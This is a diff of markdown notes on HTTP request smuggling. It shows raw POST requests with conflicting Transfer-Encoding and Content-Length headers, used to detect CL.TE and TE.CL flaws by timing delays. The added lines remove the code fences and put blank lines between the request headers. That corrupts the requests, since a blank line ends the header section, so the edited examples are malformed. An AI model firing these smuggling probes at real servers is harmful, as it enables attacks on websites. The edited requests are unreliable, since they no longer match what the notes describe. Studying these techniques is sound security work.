@@ -128,29 +128,34 @@ Transfer-Encoding
         * The back-end server uses the Transfer-Encoding header, processes the first chunk, and then waits for the next chunk to come. 
         * This will cause an observable time delay.
 
+POST / HTTP/1.1
 
-``POST / HTTP/1.1
 Host: vulnerable-website.com
+
 Transfer-Encoding: chunked
+
 Content-Length: 4
 
 1
 A
 X
-```
+
 
 
    * **Finding TE.CL vulnerabilities using timing techniques**
-```
+
 POST / HTTP/1.1
+
 Host: vulnerable-website.com
+
 Transfer-Encoding: chunked
+
 Content-Length: 6
 
 0
 
 X
-```
+
 
 * Front-end server uses the Transfer-Encoding header, it will forward only part of this request, omitting the X. 
 * The back-end server uses the Content-Length header, expects more content in the message body, and waits for the remaining content to arrive.
